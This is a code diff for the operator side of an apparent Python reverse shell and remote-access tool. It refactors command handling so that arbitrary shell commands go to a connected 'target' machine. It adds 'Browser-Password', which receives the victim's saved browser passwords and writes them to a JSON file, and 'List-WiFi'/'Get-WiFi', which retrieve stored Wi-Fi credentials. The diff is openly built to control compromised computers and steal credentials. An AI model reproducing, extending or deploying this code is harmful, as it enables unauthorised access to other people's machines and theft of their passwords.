@@ -7,6 +7,10 @@ import socket
 import json
 import sys
 import os
+import readline
+
+readline.set_completer(autoComplete)
+readline.parse_and_bind("tab: complete")
 
 init(autoreset=True)
 
@@ -19,9 +23,9 @@ class TCPServer(TCPParent):
         self.__IP: str = IP
         self.__PORT: int = int(PORT)
         self.__socket: socket.socket = self.__getVars("__socket")
-        self.__currentDir = "~"
-        self.__hostname = ""
-        self.__username = ""
+        self.__currentDir: str = "~"
+        self.__hostname: str = ""
+        self.__username: str = ""
 
     def listen(self) -> None:
         try:
@@ -86,33 +90,73 @@ class TCPServer(TCPParent):
                     self.__username, self.__hostname, self.__currentDir
                 )
                 command = input(input_string)
-                if (
-                    command.lower() in SERVER_INTERNAL_COMMAND
-                    or command.lower().split(" ")[0] in SERVER_INTERNAL_COMMAND
-                ):
-                    returns = self.__handleInternalCommand(command, address)
-                    if not returns:
-                        print()
+                if len(command) > 0:
+                    status: bool = False
+                    if (
+                        command in INTERNAL_COMMANDS
+                        or command.split(" ")[0] in INTERNAL_COMMANDS
+                    ):
+                        status = self.__handleInternalCommands(command, address)
+                    elif (
+                        command in EXTERNAL_COMMANDS
+                        or command.split(" ")[0] in EXTERNAL_COMMANDS
+                    ):
+                        status = self.__handleExternalCommands(client, command)
+                    elif (
+                        command in CUSTOM_COMMANDS
+                        or command.split(" ")[0] in CUSTOM_COMMANDS
+                    ):
+                        status = self.__handleCustomCommands(client, command)
+                    elif command in GENERAL_COMMANDS:
+                        status = self.__handleGeneralCommands(client, command)
+                    else:
+                        status = self.__handleOtherCommands(client, command)
+                    if not status:
+                        sys.stdout.write("\n")
                 else:
-                    returns = self.__handleExternalCommand(client, command)
-                    if not returns:
-                        print()
+                    sys.stdout.write(
+                        f"{Fore.CYAN}Empty command doesn't make sense.\n\n"
+                    )
+
         except KeyboardInterrupt:
             self.close(client)
+            print()
             print(self.endingStatement)
             sys.exit(0)
 
-    def __handleInternalCommand(
+    def __handleInternalCommands(
         self, command: str, address: tuple[str, int]
-    ) -> bool | None:
-        if command.lower() == "help":
+    ) -> Literal[True] | None:
+        """Internal Commands
+        Handle command that are specifically for the server-side scripts.
+        Without concerning client, it handles commands.
+
+        It doesn't send command to the client.
+
+        Args:
+            command (str): Command to execute
+            address (tuple[str, int]): Address IP: str and PORT: int of the connected client.
+
+        Returns:
+            Literal[True] | None: Representing extraspaces to print.
+        """
+        lower_command = command.lower()
+        if lower_command == "help":
             print(f"{Fore.CYAN}Help is not implemented yet!!")  # ! For now
-
-        elif command.lower() in ["cls", "clear", "clean"]:
-            self.terminalClean(command.lower())
+        elif lower_command in ["cls", "clear", "clean"]:
+            self.terminalClean(lower_command)
             return True
-
-        elif command.lower().split(" ")[0] == "echo":
+        elif lower_command.split(" ")[0] == "target":
+            try:
+                cmd = lower_command.split(" ")[1]
+                if cmd.strip() == "endpoint":
+                    print()
+                    sys.stdout.write(
+                        f"{Fore.CYAN}Target is Listening from \n{Fore.LIGHTCYAN_EX}    IP   -> {address[0]}\n    PORT -> {address[1]}\n"
+                    )
+            except ValueError:
+                pass
+        elif lower_command.split(" ")[0] == "echo":
             full_content = command.removeprefix("echo").lstrip()
 
             if ">>" in full_content:
@@ -130,44 +174,127 @@ class TCPServer(TCPParent):
             else:
                 if full_content != "":
                     print(f"{full_content}")
-
-        elif command.lower().split(" ")[0] == "target":
-            cmd = command.lower().removeprefix("target").lstrip()
-
-            if cmd == "endpoint":
-                print()
-                sys.stdout.write(
-                    f"{Fore.CYAN}Target is Listening from \n{Fore.LIGHTCYAN_EX}    IP   -> {address[0]}\n    PORT -> {address[1]}\n"
-                )
-
         else:
             print("Command is not available for now.")
 
-    def __handleExternalCommand(self, client: socket.socket, command: str) -> bool | None:
-        if len(command) > 0:
+    def __handleExternalCommands(
+        self, client: socket.socket, command: str
+    ) -> Literal[True] | None:
+        """External Commands
+        It sends command to the client and manipulate the response from the client instead of simply printing to the stdout.
+
+        Args:
+            client (socket.socket): Socket of concerning client.
+            command (str): Command to be executed.
+
+        Returns:
+            Literal[True] | None: Representing wheather to print extraspace or not
+        """
+        if command.lower() in ["pwd", "cd"]:
+            self.send(client, "pwd")
+            msg = self.isSuccess(self.read(client))
+            if msg:
+                sys.stdout.write(f"{Fore.LIGHTCYAN_EX}{msg}\n")
+        elif command.lower().startswith("cd"):
             self.send(client, command)
-            response = self.read(client)
+            msg = self.isSuccess(self.read(client))
+            if msg:
+                self.__currentDir = msg
+        return
 
-            if command.lower() == "exit":
-                self.close(client)
-                print(self.endingStatement)
-                sys.exit(0)
+    def __handleCustomCommands(
+        self, client: socket.socket, command: str
+    ) -> Literal[True] | None:
+        """Custom Commands
+        Commands defined by myself.
 
-            if response.strip() != "":
-                if response.startswith(MOD_IDENTIFIER["error"]):
-                    sys.stderr.write(f"{response.removeprefix(MOD_IDENTIFIER['error'])}")
-                elif response.startswith(MOD_IDENTIFIER["success"]):
-                    response = response.removeprefix(MOD_IDENTIFIER["success"])
-                    if command.lower().startswith("cd "):
-                        self.__currentDir = response
-                    else:
-                        sys.stdout.write(response)
-            else:
-                self.styled_print(
-                    "Command returned None", "Execution Successful:", "okay", 1
-                )
+        Args:
+            client (socket.socket): Socket of concerning client
+            command (str): Command to execute
+
+        Returns:
+            Literal[True] | None: Represent wheather to print extraspace or not.
+        """
+
+        self.send(client, command)
+        response = self.isSuccess(self.read(client))
+        if command == "Browser-Password":
+            if response:
+                input_text = input("\033[1;36mFilename >> ")
+
+                filename, ext = os.path.splitext(input_text.strip())
+                fullname = filename + (ext if ext != "" else ".json")
+                if os.path.exists(fullname):
+                    sys.stdout.write(
+                        f"{Fore.RED}Given file already exists. Do you want to overide?\n"
+                    )
+                    yn = input(f"\033[1;31mY/n").lower()
+                    if yn in ["n", "no"]:
+                        return
+                with open(fullname, "w") as file:
+                    json.dump(json.loads(response), file, indent=4)
+                sys.stdout.write(f"{Fore.CYAN}Password(s) are written to {fullname}\n")
+            return
+        elif command == "List-WiFi":
+            if response:
+                sys.stdout.write(response + "\n")
+            return
+        elif command.startswith("Get-WiFi"):
+            if response:
+                sys.stdout.write(response)
+            return
+
+    def __handleGeneralCommands(
+        self, client: socket.socket, command: str
+    ) -> Literal[True] | None:
+        """General Commands
+        This is same as Internal Command but this will be sent to the client
+
+        Args:
+            client (socket.socket): Socket to the concerning client
+            command (str): Command to send over
+
+        Returns:
+            Literal[True] | None: Indicating wheather to print extralines
+        """
+        self.send(client, command)
+        if command.lower() == "exit":
+            self.close(client)
+            print(self.endingStatement)
+            sys.exit(0)
+        return None
+
+    def __handleOtherCommands(
+        self, client: socket.socket, command: str
+    ) -> Literal[False] | None:
+        """Handle Commands that are not specific to any catergories
+
+        Args:
+            client (socket.socket): Socket of the concerning client
+            command (str): Command to execurte
+
+        Returns:
+            Literal[False] | None: Indicate wheather to print extra-line or not.
+        """
+        self.send(client, command)
+        response = self.read(client)
+
+        if response.strip() != "":
+            if response.startswith(MOD_IDENTIFIER["error"]):
+                sys.stderr.write(response.removeprefix(MOD_IDENTIFIER["error"]))
+            elif response.startswith(MOD_IDENTIFIER["success"]):
+                sys.stderr.write(response.removeprefix(MOD_IDENTIFIER["success"]))
         else:
-            print(f"{Fore.CYAN}Empty command doesn't make sense.")
+            self.styled_print(
+                "Command returned None", "Execution Successful:", "okay", 1
+            )
+
+    def isSuccess(self, response: str) -> str | None:
+        if response.startswith(MOD_IDENTIFIER["error"]):
+            sys.stderr.write(f"{response.removeprefix(MOD_IDENTIFIER['error'])}")
+        elif response.startswith(MOD_IDENTIFIER["success"]):
+            response = response.removeprefix(MOD_IDENTIFIER["success"])
+            return response
 
     def close(self, client: socket.socket) -> None:
         try:
